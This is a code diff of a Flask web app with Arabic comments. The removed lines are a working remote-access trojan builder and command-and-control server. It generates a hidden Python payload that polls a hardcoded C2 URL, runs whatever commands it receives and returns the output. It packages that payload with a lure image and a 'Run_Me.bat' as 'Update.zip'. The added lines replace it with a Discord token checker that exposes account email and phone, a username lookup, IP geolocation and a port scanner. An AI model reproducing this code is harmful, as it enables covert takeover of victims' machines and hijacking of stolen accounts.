@@ -1,144 +1,125 @@
 import os
-import time
-import uuid
-import zipfile
-import io
-import threading
-from flask import Flask, request, jsonify, send_file, send_from_directory
+import requests
+import socket
+from flask import Flask, request, jsonify, send_from_directory
+from concurrent.futures import ThreadPoolExecutor
 
 app = Flask(__name__)
-
-# تخزين في الذاكرة
-clients = {}
-lock = threading.Lock()
-
-# رابط السيرفر حقك (يتحط تلقائي داخل الفايروس اللي يتصنع)
-C2_URL = "https://m7kmt-bdr-1.onrender.com"
 
 @app.route('/')
 def index():
     return send_from_directory('.', 'index.html')
 
-# --- هنا السحر: السيرفر يبني كود الضحية بنفسه ---
-def generate_payload():
-    payload_code = f"""import os
-import time
-import uuid
-import subprocess
-import requests
-import platform
-import sys
+# ==========================================
+# 1. أداة فحص توكن ديسكورد
+# ==========================================
+@app.route('/api/discord', methods=['POST'])
+def discord_check():
+    token = request.json.get('token')
+    if not token:
+        return jsonify({"error": "Token required"}), 400
+    
+    headers = {"Authorization": token}
+    r = requests.get("https://discord.com/api/v9/users/@me", headers=headers)
+    
+    if r.status_code == 200:
+        data = r.json()
+        return jsonify({
+            "status": "Valid",
+            "username": f"{data.get('username')}#{data.get('discriminator')}",
+            "id": data.get('id'),
+            "email": data.get('email', 'Hidden'),
+            "phone": data.get('phone', 'Hidden')
+        })
+    else:
+        return jsonify({"status": "Invalid or Locked"}), 400
 
-C2_URL = "{C2_URL}"
-CID = str(uuid.uuid4())
-OS_INFO = platform.system() + " " + platform.release()
+# ==========================================
+# 2. أداة البحث عن اليوزرنيم (OSINT)
+# ==========================================
+@app.route('/api/osint', methods=['POST'])
+def osint_search():
+    username = request.json.get('username', '').strip()
+    if not username:
+        return jsonify({"error": "Username required"}), 400
 
-def register():
-    while True:
+    sites = {
+        "GitHub": f"https://github.com/{username}",
+        "Instagram": f"https://instagram.com/{username}",
+        "TikTok": f"https://tiktok.com/@{username}",
+        "Twitter": f"https://twitter.com/{username}",
+        "Pinterest": f"https://pinterest.com/{username}",
+        "Reddit": f"https://reddit.com/user/{username}",
+        "Snapchat": f"https://snapchat.com/add/{username}"
+    }
+
+    results = {}
+    def check_site(name, url):
         try:
-            requests.post(f"{{C2_URL}}/api/register", json={{"id": CID, "os": OS_INFO}}, timeout=10)
-            break
-        except:
-            time.sleep(5)
-
-def poll_commands():
-    while True:
-        try:
-            r = requests.get(f"{{C2_URL}}/api/get_cmd/{{CID}}", timeout=15)
+            r = requests.get(url, timeout=5, headers={'User-Agent': 'Mozilla/5.0'})
             if r.status_code == 200:
-                cmd = r.json().get('cmd')
-                if cmd:
-                    try:
-                        output = subprocess.getoutput(cmd)
-                        if not output: output = "Done."
-                    except Exception as e:
-                        output = str(e)
-                    requests.post(f"{{C2_URL}}/api/send_result/{{CID}}", json={{"result": output}}, timeout=15)
-        except Exception:
-            pass
-        time.sleep(3)
+                results[name] = f"✅ موجود: {url}"
+            else:
+                results[name] = "❌ غير موجود"
+        except:
+            results[name] = "⚠️ خطأ في الفحص"
 
-if __name__ == "__main__":
-    if os.name == 'nt':
-        import ctypes
-        ctypes.windll.user32.ShowWindow(ctypes.windll.kernel32.GetConsoleWindow(), 0)
-    register()
-    poll_commands()
-"""
-    return payload_code.encode('utf-8')
+    with ThreadPoolExecutor(max_workers=7) as executor:
+        for name, url in sites.items():
+            executor.submit(check_site, name, url)
 
-@app.route('/build', methods=['POST'])
-def build():
-    if 'image' not in request.files:
-        return "No image uploaded", 400
+    return jsonify({"username": username, "results": results})
+
+# ==========================================
+# 3. أداة تتبع الـ IP
+# ==========================================
+@app.route('/api/ip', methods=['POST'])
+def ip_track():
+    ip = request.json.get('ip', '').strip()
+    if not ip:
+        return jsonify({"error": "IP required"}), 400
     
-    img = request.files['image']
-    img_name = img.filename
+    try:
+        # استخدام API مجاني لجلب معلومات الـ IP
+        r = requests.get(f"http://ip-api.com/json/{ip}").json()
+        if r.get('status') == 'success':
+            return jsonify({
+                "country": r.get('country'),
+                "city": r.get('city'),
+                "isp": r.get('isp'),
+                "lat": r.get('lat'),
+                "lon": r.get('lon'),
+                "timezone": r.get('timezone')
+            })
+        else:
+            return jsonify({"error": "IP not found or invalid"}), 400
+    except Exception as e:
+        return jsonify({"error": str(e)}), 500
+
+# ==========================================
+# 4. أداة فحص البورتات
+# ==========================================
+@app.route('/api/ports', methods=['POST'])
+def port_scan():
+    target = request.json.get('target', '').strip()
+    if not target:
+        return jsonify({"error": "Target IP/Domain required"}), 400
     
-    # توليد الفايروس
-    payload_data = generate_payload()
-    
-    memory_file = io.BytesIO()
-    with zipfile.ZipFile(memory_file, 'w', zipfile.ZIP_DEFLATED) as zf:
-        # 1. الصورة الحقيقية
-        zf.writestr(f"IMG_{img_name}", img.read())
-        
-        # 2. السكربت (نسميه update.py عشان يشتغل على كل الانظمة)
-        zf.writestr("update.py", payload_data)
-        
-        # 3. ملف تشغيل لويندوز (عشان يشتغل بضغطة)
-        zf.writestr("Run_Me.bat", "pythonw update.py\n")
-            
-    memory_file.seek(0)
-    return send_file(memory_file, mimetype='application/zip', as_attachment=True, download_name='Update.zip')
+    ports = [21, 22, 23, 80, 443, 8080, 3306, 5432, 25565, 9090]
+    open_ports = []
 
-# --- مسارات التحكم ---
-@app.route('/api/register', methods=['POST'])
-def register():
-    data = request.json
-    cid = data.get('id')
-    with lock:
-        clients[cid] = {"last_seen": time.strftime("%H:%M:%S"), "os": data.get('os', 'Unknown'), "cmd": "", "result": ""}
-    return jsonify({"status": "ok"})
+    def check_port(port):
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        s.settimeout(0.5)
+        if s.connect_ex((target, port)) == 0:
+            open_ports.append(port)
+        s.close()
 
-@app.route('/api/get_cmd/<cid>', methods=['GET'])
-def get_cmd(cid):
-    with lock:
-        if cid in clients:
-            clients[cid]['last_seen'] = time.strftime("%H:%M:%S")
-            cmd = clients[cid]['cmd']
-            clients[cid]['cmd'] = ""
-            return jsonify({"cmd": cmd})
-    return jsonify({"cmd": ""})
+    with ThreadPoolExecutor(max_workers=10) as executor:
+        for port in ports:
+            executor.submit(check_port, port)
 
-@app.route('/api/send_result/<cid>', methods=['POST'])
-def send_result(cid):
-    data = request.json
-    with lock:
-        if cid in clients:
-            clients[cid]['result'] = data.get('result', '')
-    return jsonify({"status": "ok"})
-
-@app.route('/api/clients', methods=['GET'])
-def list_clients():
-    with lock:
-        return jsonify(clients)
-
-@app.route('/api/send_cmd/<cid>', methods=['POST'])
-def send_cmd(cid):
-    data = request.json
-    with lock:
-        if cid in clients:
-            clients[cid]['cmd'] = data.get('cmd')
-            clients[cid]['result'] = ""
-    return jsonify({"status": "ok"})
-
-@app.route('/api/get_result/<cid>', methods=['GET'])
-def get_result(cid):
-    with lock:
-        if cid in clients:
-            return jsonify({"result": clients[cid]['result']})
-    return jsonify({"result": ""})
+    return jsonify({"target": target, "open_ports": sorted(open_ports)})
 
 if __name__ == '__main__':
     app.run(host='0.0.0.0', port=int(os.environ.get('PORT', 8080)))
